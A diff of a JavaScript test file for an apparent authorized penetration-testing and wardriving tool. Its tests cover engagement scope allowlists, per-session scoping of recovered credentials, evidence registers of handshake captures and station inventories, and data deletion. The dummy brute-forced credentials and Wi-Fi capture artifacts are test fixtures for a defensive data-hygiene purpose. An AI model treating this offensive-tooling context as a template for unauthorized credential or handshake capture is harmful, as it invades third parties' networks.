-  assert.equal(sent[0].payload.scope_id, null);
-  assert.equal(sent[0].payload.mode, 'ALLOWLIST');
-  assert.deepEqual(sent[0].payload.targets, []);
-  // Returned so the caller can tell the operator what is now in force — the
-  // AppShell uses the absent engagement_name to warn that nothing is armed.
-  assert.equal(result.engagement_name, null);
-});
-
-test('the active scope and its targets reach the engine verbatim', async () => {
-  const id = await createScope(scopeInput({
-    targets: [{ kind: 'CIDR', value: '10.0.0.0/24' }, { kind: 'BSSID', value: 'AA:BB:CC:DD:EE:FF' }],
-  }));
-  await activateScope(id);
-  const { sent } = await withSendStub(null, () => pushScopeToEngine('nat'));
-  const payload = sent[0].payload;
-  assert.equal(payload.scope_id, id);
-  assert.equal(payload.engagement_name, 'ACME Q3');
-  assert.equal(payload.authorized_by, 'CISO');
-  assert.equal(payload.operator, 'nat');
-  assert.deepEqual(
-    payload.targets.map(t => `${t.kind}:${t.value}`).sort(),
-    ['BSSID:AA:BB:CC:DD:EE:FF', 'CIDR:10.0.0.0/24']
-  );
-});
-
-test('a failed push throws rather than letting the caller assume the gate is armed', async () => {
-  /*
-    The second load-bearing property. If this resolved quietly, the operator
-    would be told the scope was applied while the engine was running against
-    something else — and every offensive command after that would be gated by an
-    allowlist nobody chose. The AppShell and the Settings page both surface the
-    throw.
-  */
-  const id = await createScope(scopeInput());
-  await activateScope(id);
-  await assert.rejects(
-    () => withSendStub(() => { throw new Error('engine not connected'); },
-                       () => pushScopeToEngine('nat')),
-    /engine not connected/
-  );
-});
-
-test('a scope status request asks the engine for its own view', async () => {
-  // The operator needs the engine's answer, not the frontend's belief about it:
-  // the whole point is to detect the two having drifted apart.
-  const { sent } = await withSendStub(null, () => requestScopeStatus());
-  assert.deepEqual(sent.map(s => s.cmd), ['get_scope']);
-});
-
 /*
-  ── The vault snapshot that belonged to every engagement at once ─────────────
+  ── Deleting a survey left its evidence rows in the file ──────────────────────
 
-  `getCredentialsForArchive` was `SELECT ... FROM credentials ORDER BY
-  discovered_at DESC` with no scope at all, and `toHostInput` in
-  `report/archive.ts` attaches a credential to a host on `target_ip === host.ip`
-  and nothing else.
-
-  RFC1918 gateway addresses collide across virtually every engagement, so
-  `admin/admin` recovered on 192.168.1.1 at one client reappeared weeks later as a
-  finding against a different client's 192.168.1.1 -- scored 100, CRITICAL,
-  CONFIRMED, over the words "A working credential was recovered ... This is
-  demonstrated access, not a theoretical weakness." About a host nothing had ever
-  been tried against.
-
-  `session_id` and its index have been on this table since migration 005. The
-  query simply never used them.
+  `evidence_files` carries `mission_id` / `session_id` with no foreign key, so
+  nothing cascades to it, and removing a survey hid its rows from the interface
+  while leaving them on disk. The table outlived the capture feature that wrote
+  it (v1.x data stays until purged), so per-item deletion still has to clear it.
 */
 
-test('an archive snapshot carries only its own session\'s credentials', async () => {
-  await ensureVault();
-  await saveCredential('192.168.1.1', 80, 'HTTP', 'admin', 'admin', 'bruteforce', 'SESSION-A');
-  await saveCredential('192.168.1.1', 22, 'SSH', 'root', 'toor', 'bruteforce', 'SESSION-B');
-
-  const forB = await getCredentialsForArchive('SESSION-B');
-  assert.equal(forB.length, 1, 'another engagement\'s credential reached this archive');
-  assert.equal(forB[0].username, 'root');
-  assert.equal(forB[0].session_id, 'SESSION-B');
-});
-
-test('the same address in two engagements does not leak between them', async () => {
-  await ensureVault();
-  await saveCredential('10.0.0.1', 80, 'HTTP', 'admin', 'admin', 'bruteforce', 'SESSION-C');
-
-  const forD = await getCredentialsForArchive('SESSION-D');
-  assert.deepEqual(forD, [],
-    'a session with no credentials of its own inherited another session\'s');
-});
-
-test('a snapshot with no session id includes nothing rather than everything', async () => {
-  await ensureVault();
-  await saveCredential('172.16.0.1', 80, 'HTTP', 'admin', 'admin', 'bruteforce', 'SESSION-E');
-
-  /*
-    The safe failure direction. With no session there is nothing to scope by, and
-    an unscoped snapshot is the defect itself. A report that omits a credential
-    understates what was found, which a reader can recover from; one that invents
-    a demonstrated login against a stranger's host cannot be recovered from.
-  */
-  for (const missing of [null, undefined, '']) {
-    assert.deepEqual(await getCredentialsForArchive(missing), [],
-      `a ${JSON.stringify(missing)} session id returned rows`);
-  }
-});
-
-test('the snapshot still never carries a cleartext password', async () => {
-  // The property this function already had, which the scoping must not disturb:
-  // the archive is written into the same database file as the vault, so it holds
-  // ciphertext or it undoes the encryption entirely.
-  await ensureVault();
-  await saveCredential('10.1.1.1', 22, 'SSH', 'admin', 'TopSecret123!', 'bruteforce', 'SESSION-F');
-
-  const rows = await getCredentialsForArchive('SESSION-F');
-  assert.equal(rows.length, 1);
-  const serialised = JSON.stringify(rows);
-  assert.ok(!serialised.includes('TopSecret123!'),
-    'the plaintext password appears in the archive snapshot');
-  assert.ok(rows[0].password_cipher, 'the ciphertext is missing');
-});
-
-/*
-  ── Two per-archive report sections that read the whole installation ─────────
-
-  `getEvidence` took only a limit and returned every row in `evidence_files`, while
-  the PDF prints the result as the EVIDENCE REGISTER, introduced as "the artifacts
-  behind its findings". So exporting engagement A's archive listed B's and C's
-  captures — filename, filesystem path, SSID, BSSID and SHA-256 — as evidence for A.
-
-  `getClientsForBssid` had no mission filter, and the report states "N station(s) were
-  observed ASSOCIATED with this access point" under a heading that says "during the
-  survey". Re-survey the same estate for a different client and Monday's archive listed
-  Wednesday's stations with Wednesday's timestamps.
-
-  `mission_id` and its index have been on both tables since migration 009.
-*/
-
-test('the evidence register carries only the missions being exported', async () => {
-  await recordEvidence({ kind: 'handshake_pcap', path: 'C:/a.pcap', filename: 'a.pcap',
-                         sha256: 'aa', bssid: 'AA:BB:CC:DD:EE:01', mission_id: 'M-A' });
-  await recordEvidence({ kind: 'handshake_pcap', path: 'C:/b.pcap', filename: 'b.pcap',
-                         sha256: 'bb', bssid: 'AA:BB:CC:DD:EE:02', mission_id: 'M-B' });
-
-  const forA = await getEvidence(['M-A']);
-  assert.equal(forA.length, 1, "another engagement's artifact reached this register");
-  assert.equal(forA[0].filename, 'a.pcap');
-});
-
-test('a multi-archive export carries every mission in it and no others', async () => {
-  await recordEvidence({ kind: 'pmkid_hc22000', path: 'C:/c.hc', filename: 'c.hc',
-                         sha256: 'cc', mission_id: 'M-C' });
-  await recordEvidence({ kind: 'pmkid_hc22000', path: 'C:/d.hc', filename: 'd.hc',
-                         sha256: 'dd', mission_id: 'M-D' });
-
-  const names = (await getEvidence(['M-C', 'M-D'])).map(r => r.filename).sort();
-  assert.deepEqual(names, ['c.hc', 'd.hc']);
-});
-
-test('an export with no mission id lists nothing rather than everything', async () => {
-  await recordEvidence({ kind: 'handshake_pcap', path: 'C:/e.pcap', filename: 'e.pcap',
-                         sha256: 'ee', mission_id: 'M-E' });
-  // The safe direction: a register that omits an artifact understates the document,
-  // and one that credits this engagement with a stranger's capture cannot be taken
-  // back once it has been delivered.
-  assert.deepEqual(await getEvidence([]), []);
-  assert.deepEqual(await getEvidence([null, undefined, '']), []);
-});
-
-test('the verification sweep is still installation-wide, and says so in its name', async () => {
-  // Re-hashing files on this machine's disk is a property of the installation, not
-  // of one engagement, so this read is deliberately unscoped — under a name that
-  // cannot be mistaken for the register's.
-  await recordEvidence({ kind: 'handshake_pcap', path: 'C:/f.pcap', filename: 'f.pcap',
-                         sha256: 'ff', mission_id: 'M-F' });
-  await recordEvidence({ kind: 'handshake_pcap', path: 'C:/g.pcap', filename: 'g.pcap',
-                         sha256: 'gg', mission_id: 'M-G' });
-  const all = await getAllEvidenceForVerification(1000);
-  const names = all.map(r => r.filename);
-  assert.ok(names.includes('f.pcap') && names.includes('g.pcap'));
-});
-
-test('a station list is scoped to the survey that observed it', async () => {
-  await recordClient({ mac: '11:22:33:44:55:01', associated_bssid: 'AA:BB:CC:DD:EE:10',
-                       probe_count: 1 }, 'M-MON');
-  await recordClient({ mac: '11:22:33:44:55:02', associated_bssid: 'AA:BB:CC:DD:EE:10',
-                       probe_count: 1 }, 'M-WED');
-
-  const monday = await getClientsForBssid('AA:BB:CC:DD:EE:10', 'M-MON');
-  assert.equal(monday.length, 1, "a later survey's station appeared in this one");
-  assert.equal(monday[0].mac, '11:22:33:44:55:01');
-});
-
-test('a station list with no mission id is empty, not the whole table', async () => {
-  await recordClient({ mac: '11:22:33:44:55:03', associated_bssid: 'AA:BB:CC:DD:EE:11',
-                       probe_count: 1 }, 'M-MON');
-  // "N stations were observed during the survey" cannot be stated without knowing
-  // which survey, so there is nothing honest to return.
-  assert.deepEqual(await getClientsForBssid('AA:BB:CC:DD:EE:11', null), []);
-});
-
-test('the BSSID match stays case-insensitive within a mission', async () => {
-  await recordClient({ mac: '11:22:33:44:55:04', associated_bssid: 'aa:bb:cc:dd:ee:12',
-                       probe_count: 1 }, 'M-MON');
-  const rows = await getClientsForBssid('AA:BB:CC:DD:EE:12', 'M-MON');
-  assert.equal(rows.length, 1);
-});
-
-/*
-  ── A reading nothing took, stored as a measurement ──────────────────────────
-
-  The `strongest_rssi` upsert was
-  `MAX(COALESCE(clients.strongest_rssi, -127), COALESCE(excluded.strongest_rssi, -127))`,
-  so two unknowns became a hard -127 — a fabricated measurement, indistinguishable
-  from one a radio actually took, and the same defect class as the
-  `scan_logs.rssi ?? -90` write that `wardrivingDB` records against itself.
-
-  It was reached on nearly every station: the only producer of client rows is
-  `probe_monitor.py`, whose `observe_probe` call passes no rssi, while `probe_count`
-  increments on every probe — so the second probe from any station took the conflict
-  path.
-*/
-
-test('a station with no signal reading keeps none after a second sighting', async () => {
-  await recordClient({ mac: '22:33:44:55:66:01', probe_count: 1 }, 'M-RSSI');
-  await recordClient({ mac: '22:33:44:55:66:01', probe_count: 2 }, 'M-RSSI');
-
-  const rows = await getClients(50);
-  const row = rows.find(r => r.mac === '22:33:44:55:66:01');
-  assert.equal(row.strongest_rssi, null,
-    'two unknowns were resolved into a measurement of -127');
-});
-
-test('the stronger of two readings still wins', async () => {
-  await recordClient({ mac: '22:33:44:55:66:02', probe_count: 1, strongest_rssi: -80 }, 'M-RSSI');
-  await recordClient({ mac: '22:33:44:55:66:02', probe_count: 2, strongest_rssi: -52 }, 'M-RSSI');
-
-  const row = (await getClients(50)).find(r => r.mac === '22:33:44:55:66:02');
-  assert.equal(row.strongest_rssi, -52);
-});
-
-test('a weaker later reading does not replace a stronger one', async () => {
-  await recordClient({ mac: '22:33:44:55:66:03', probe_count: 1, strongest_rssi: -52 }, 'M-RSSI');
-  await recordClient({ mac: '22:33:44:55:66:03', probe_count: 2, strongest_rssi: -80 }, 'M-RSSI');
-
-  const row = (await getClients(50)).find(r => r.mac === '22:33:44:55:66:03');
-  assert.equal(row.strongest_rssi, -52);
-});
-
-test('a single reading survives a later sighting that has none', async () => {
-  // MAX ignores NULL in SQLite, so a real measurement is not erased by a probe that
-  // carried no signal — which is the behaviour the COALESCE was reaching for and got
-  // wrong by inventing a floor instead.
-  await recordClient({ mac: '22:33:44:55:66:04', probe_count: 1, strongest_rssi: -60 }, 'M-RSSI');
-  await recordClient({ mac: '22:33:44:55:66:04', probe_count: 2 }, 'M-RSSI');
-
-  const row = (await getClients(50)).find(r => r.mac === '22:33:44:55:66:04');
-  assert.equal(row.strongest_rssi, -60);
-});
-
-test('a first reading arriving late is taken', async () => {
-  await recordClient({ mac: '22:33:44:55:66:05', probe_count: 1 }, 'M-RSSI');
-  await recordClient({ mac: '22:33:44:55:66:05', probe_count: 2, strongest_rssi: -58 }, 'M-RSSI');
-
-  const row = (await getClients(50)).find(r => r.mac === '22:33:44:55:66:05');
-  assert.equal(row.strongest_rssi, -58);
-});
-
-/*
-  ── Deleting a survey left somebody else's data in the file ──────────────────
-
-  `clients` and `evidence_files` carry `mission_id` / `session_id` with no foreign key,
-  so nothing cascades to them, and every read filters by that column — which meant
-  removing a survey from the archive hid them from the interface while leaving them on
-  disk. Both hold third-party data: `clients` is the station inventory (MAC, vendor,
-  probed SSIDs) collected from devices belonging to people who are not the client, and
-  `evidence_files` holds the filesystem paths and SHA-256 of captured handshakes.
-  `credentials` was the same for a sweep, and those are recovered passwords.
-
-  `purgeCollectedData` always cleared them, so only per-item deletion was affected —
-  which is the deletion an operator reaches for when they mean "remove this one".
-*/
-
-test('deleting a mission takes its station inventory with it', async () => {
-  await createMission('M-DEL', 'Estate A');
-  await recordClient({ mac: '33:44:55:66:77:01', vendor: 'Apple', probe_count: 1 }, 'M-DEL');
-  await recordClient({ mac: '33:44:55:66:77:02', vendor: 'Dell', probe_count: 1 }, 'M-KEEP');
-
-  await deleteMission('M-DEL');
-
-  const macs = (await getClients(100)).map(c => c.mac);
-  assert.ok(!macs.includes('33:44:55:66:77:01'), 'the deleted mission left a station behind');
-  assert.ok(macs.includes('33:44:55:66:77:02'), 'another mission lost a station');
-});
+const evidenceRow = (filename, ids) => raw().execute(
+  `INSERT INTO evidence_files (kind, path, filename, sha256, mission_id, session_id)
+   VALUES ('handshake_pcap', $1, $2, $3, $4, $5)`,
+  ['C:/' + filename, filename, 'h-' + filename, ids.mission_id ?? null, ids.session_id ?? null],
+);
+const evidenceNames = async () =>
+  (await raw().select('SELECT filename FROM evidence_files')).map(r => r.filename);
 
 test('deleting a mission takes its evidence register rows with it', async () => {
   await createMission('M-DEL2', 'Estate B');
-  await recordEvidence({ kind: 'handshake_pcap', path: 'C:/del.pcap', filename: 'del.pcap',
-                         sha256: 'dd1', mission_id: 'M-DEL2' });
-  await recordEvidence({ kind: 'handshake_pcap', path: 'C:/keep.pcap', filename: 'keep.pcap',
-                         sha256: 'kk1', mission_id: 'M-KEEP2' });
+  await evidenceRow('del.pcap', { mission_id: 'M-DEL2' });
+  await evidenceRow('keep.pcap', { mission_id: 'M-KEEP2' });
 
   await deleteMission('M-DEL2');
 
-  const names = (await getAllEvidenceForVerification(500)).map(r => r.filename);
+  const names = await evidenceNames();
   assert.ok(!names.includes('del.pcap'), 'a capture path survived its mission');
   assert.ok(names.includes('keep.pcap'), 'another mission lost its evidence');
 });
 
-test('deleting a sweep takes its recovered credentials with it', async () => {
-  await ensureVault();
-  await createSession('S-DEL', '10.9.0.0/24', 'QUICK', 'eth0');
-  await saveCredential('10.9.0.1', 22, 'SSH', 'root', 'hunter2', 'bruteforce', 'S-DEL');
-  await saveCredential('10.9.0.2', 22, 'SSH', 'root', 'hunter3', 'bruteforce', 'S-KEEP');
-
-  await deleteSession('S-DEL');
-
-  const left = await getCredentialsForArchive('S-DEL');
-  assert.deepEqual(left, [], 'a deleted sweep kept its credentials');
-  assert.equal((await getCredentialsForArchive('S-KEEP')).length, 1,
-    'another sweep lost its credentials');
-});
-
 test('deleting a sweep takes its evidence register rows with it', async () => {
   await createSession('S-DEL2', '10.9.1.0/24', 'QUICK', 'eth0');
-  await recordEvidence({ kind: 'pmkid_hc22000', path: 'C:/s-del.hc', filename: 's-del.hc',
-                         sha256: 'sd1', session_id: 'S-DEL2' });
+  await evidenceRow('s-del.hc', { session_id: 'S-DEL2' });
 
   await deleteSession('S-DEL2');
 
-  const names = (await getAllEvidenceForVerification(500)).map(r => r.filename);
+  const names = await evidenceNames();
   assert.ok(!names.includes('s-del.hc'), 'a capture path survived its sweep');
 });
 
@@ -2036,40 +1179,3 @@ test('a wardriving mission keeps its findings when a sweep is deleted', async ()
   assert.equal(findings.length, 1, 'a mission lost its findings to an unrelated sweep');
 });
 
-/*
-  ── One active engagement, enforced by the file ───────────────────────────────
-
-  008 declared this invariant in a comment and left it to `activateScope`, on the stated
-  grounds that "SQLite has no clean partial-unique constraint for it across all
-  supported versions". Partial indexes have been in SQLite since 3.8.0 in 2013.
-
-  It is worth enforcing because of what the row is: the active scope is the
-  authorization record `policy.py` gates every offensive command against, and that the
-  report's refusals section is written from. Two active at once would make "which
-  authorization covered this command?" unanswerable.
-*/
-
-test('a second engagement cannot be activated while one is active', async () => {
-  const a = await createScope(scopeInput({ engagement_name: 'Client A' }));
-  const b = await createScope(scopeInput({ engagement_name: 'Client B' }));
-  await activateScope(a);
-  await assert.rejects(
-    () => raw().execute('UPDATE engagement_scope SET is_active = 1 WHERE id = $1', [b]),
-    'the database allowed two simultaneously active engagements',
-  );
-});
-
-test('activating a scope deactivates the previous one', async () => {
-  // The clear-then-set order is what satisfies the index; this pins the behaviour so a
-  // future refactor that reverses it fails here rather than at an operator's desk.
-  const a = await createScope(scopeInput({ engagement_name: 'Client C' }));
-  const b = await createScope(scopeInput({ engagement_name: 'Client D' }));
-  await activateScope(a);
-  await activateScope(b);
-
-  const active = await getActiveScope();
-  assert.equal(active?.engagement_name, 'Client D');
-  const count = await raw().select(
-    'SELECT COUNT(*) as n FROM engagement_scope WHERE is_active = 1');
-  assert.equal(count[0].n, 1);
-});
